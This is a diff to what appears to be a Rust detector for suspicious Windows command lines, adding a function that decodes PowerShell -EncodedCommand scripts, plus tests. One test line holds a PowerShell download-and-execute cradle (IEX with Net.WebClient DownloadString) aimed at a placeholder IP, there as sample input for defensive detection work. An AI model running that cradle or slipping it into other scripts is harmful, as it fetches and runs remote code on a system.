@@ -524,6 +524,12 @@ fn obfuscated(raw: &str) -> Option<String> {
     None
 }
 
+/// What `powershell -EncodedCommand <base64>` runs, for whoever shows a command line: the
+/// decoded script when the command carries one and it reads as text.
+pub fn decoded(commandline: &str) -> Option<String> {
+    encoded_command(&fold(commandline)).filter(|(_, reads)| *reads).map(|(text, _)| text)
+}
+
 /// The script of `powershell -EncodedCommand <base64>`: the decoded text and whether it
 /// reads as text. `None` when the command carries no encoded command.
 fn encoded_command(whole: &str) -> Option<(String, bool)> {
@@ -660,6 +666,8 @@ mod tests {
         assert!(hits[2].title.contains("(inside the encoded command)"), "{}", hits[2].title);
         // a harmless encoded command is the encoded rule alone
         assert_eq!(win(&format!("powershell -e {}", encode("Get-Date | Out-Null; exit 0"))), ["CMD-PS-ENCODED"]);
+        assert_eq!(decoded(&format!("powershell -nop -enc {}", encode("IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.7/a')"))).as_deref(), Some("IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.7/a')"));
+        assert_eq!(decoded("powershell -c whoami"), None);
         // Base64 that is not UTF-16 text
         let hits = judge("evtx:4688", "", "powershell -enc /////////////////////w==");
         assert_eq!(hits.len(), 1);
